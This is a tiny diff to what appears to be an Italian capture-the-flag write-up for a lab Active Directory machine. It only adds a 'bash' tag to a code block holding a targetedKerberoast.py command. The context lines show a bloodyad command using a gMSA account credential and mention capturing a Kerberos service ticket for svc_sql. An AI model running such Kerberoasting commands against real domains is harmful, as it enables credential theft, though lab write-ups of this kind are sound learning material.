@@ -240,7 +240,7 @@ bloodyad --host dc01.vintage.htb -d vintage.htb -u 'gmsa01$' -p 'e082d85e0e0e5c2
 
 ho lanciato nuovamente il **Kerberoast** e ho catturato il **TGS** per **`svc_sql`**.
 
-```
+```bash
 python3 targetedKerberoast.py -d vintage.htb -k --no-pass --dc-host dc01.vintage.htb
 ```
 
